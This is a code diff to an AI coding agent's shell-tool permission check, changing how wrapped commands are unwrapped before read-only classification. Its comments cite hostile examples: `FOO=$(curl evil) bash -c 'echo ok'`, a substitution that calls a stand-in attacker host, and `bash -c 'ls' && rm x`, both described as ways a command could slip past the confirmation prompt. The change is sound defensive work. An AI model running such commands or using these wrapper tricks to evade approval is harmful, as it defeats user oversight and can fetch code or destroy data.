@@ -105,6 +105,7 @@ import {
   type ShellType,
   splitCommands,
   stripShellWrapper,
+  unwrapPlainShell,
 } from '../utils/shell-utils.js';
 import { parse, type ControlOperator } from 'shell-quote';
 import { createDebugLogger } from '../utils/debugLogger.js';
@@ -3313,8 +3314,7 @@ export class ShellToolInvocation extends BaseToolInvocation<
   /**
    * AST-based permission check for the shell command.
    * - An explicit `directory` outside the workspace → 'ask'
-   * - Substitution-bearing commands (any form, including inside an
-   *   env-prefix wrapper that `stripShellWrapper` would discard) → 'ask'
+   * - Substitution-bearing commands → 'ask'
    * - Read-only commands (via AST analysis) → 'allow'
    * - All other commands → 'ask'
    */
@@ -3323,18 +3323,13 @@ export class ShellToolInvocation extends BaseToolInvocation<
     // Like read_file outside the workspace: ask rather than reject at build
     // time, so an approval (or YOLO) can let it run.
     if (this.isDirectoryOutsideWorkspace()) return 'ask';
-    // Gate on the RAW command before `stripShellWrapper` runs.
-    // `stripShellWrapper` drops leading env-assignment tokens AND
-    // unwraps `bash -c '...'` to its inner script — so for
-    // `FOO=$(curl evil) bash -c 'echo ok'` the stripped form is just
-    // `echo ok`, which the AST classifies as read-only. Without this
-    // gate the command auto-executes silently with no confirmation
-    // dialog and no warning. See PR #4386 R6 (cid 3298521039).
     if (hasShellSubstitution(this.params.command)) {
       return 'ask';
     }
 
-    const command = stripShellWrapper(this.params.command);
+    // Not `stripShellWrapper`: it drops leading assignments and everything
+    // after the script, so `bash -c 'ls' && rm x` would be judged as `ls`.
+    const command = unwrapPlainShell(this.params.command);
 
     // AST-based read-only detection
     try {
